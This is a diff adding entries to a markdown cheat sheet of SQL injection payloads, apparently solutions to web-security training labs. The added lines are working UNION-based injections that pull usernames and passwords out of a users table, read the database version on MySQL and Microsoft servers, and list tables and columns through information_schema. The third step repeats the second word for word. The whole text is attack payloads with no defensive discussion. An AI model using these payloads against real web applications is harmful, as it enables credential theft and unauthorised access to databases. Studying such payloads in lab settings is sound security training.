@@ -24,6 +24,25 @@ and password to anything
 setting category to +UNION+SELECT+NULL,NULL--
 '''
 
+## Task: SQL injection UNION attack, retrieving multiple values in a single column
+'''
+'+UNION+SELECT+NULL,username||'~'||password+FROM+users--
+'''
+
+## Task: SQL injection attack, querying the database type and version on MySQL and Microsoft
+'''
+'+UNION+SELECT+@@version,+NULL#
+'''
+
+## Task: listing the database contents on non-Oracle databases
+'''
+1. '+UNION+SELECT+table_name,+NULL+FROM+information_schema.tables--
+
+2. '+UNION+SELECT+column_name,+NULL+FROM+information_schema.columns+WHERE+table_name='users_abcdef'--
+
+3. '+UNION+SELECT+column_name,+NULL+FROM+information_schema.columns+WHERE+table_name='users_abcdef'--
+'''
+
 ## Other injections
 
 | Task | Injection | More |
